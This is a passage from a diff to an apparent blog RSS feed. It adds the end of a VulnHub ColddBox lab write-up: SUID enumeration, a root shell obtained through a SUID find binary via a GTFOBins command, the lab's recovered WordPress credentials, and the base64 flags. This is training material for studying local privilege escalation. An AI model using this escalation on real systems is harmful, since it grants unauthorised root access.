+<p>Continuing local enumeration, I searched for SUID binaries.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>find / -type f -perm -4000 -ls 2&gt;/dev/null
+</span></span></code></pre></div><p>Among the results was an unusual entry:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>/usr/bin/find
+</span></span></code></pre></div><p>The <code>find</code> binary had the SUID bit set.</p>
+<p>According to GTFOBins, <code>find</code> can be abused to execute commands with elevated privileges when it has the SUID permission.</p>
+<p>Running:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>/usr/bin/find . -exec /bin/sh -p <span style="color:#ae81ff">\;</span> -quit
+</span></span></code></pre></div><p>spawned a root shell.</p>
+<p><img alt="Root Shell" loading="lazy" src="/images/vulnhub/colddbox/root.png"></p>
+<hr>
+<h2 id="credentials">Credentials</h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>WordPress
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>C0ldd:9876543210
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>Recovered
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>hugo:password123456
+</span></span></code></pre></div><hr>
+<h2 id="flags">Flags</h2>
+<h3 id="user">User</h3>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>RmVsaWNpZGFkZXMsIHByaW1lciBuaXZlbCBjb25zZWd1aWRvIQ==
+</span></span></code></pre></div><p>Decoded:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>Felicidades, primer nivel conseguido!
+</span></span></code></pre></div><h3 id="root">Root</h3>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>wqFGZWxpY2lkYWRlcywgbcOhcXVpbmEgY29tcGxldGFkYSE=
+</span></span></code></pre></div><p>Decoded:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>¡Felicidades, máquina completada!
+</span></span></code></pre></div>]]></content:encoded>
     </item>
-    
   </channel>
 </rss>
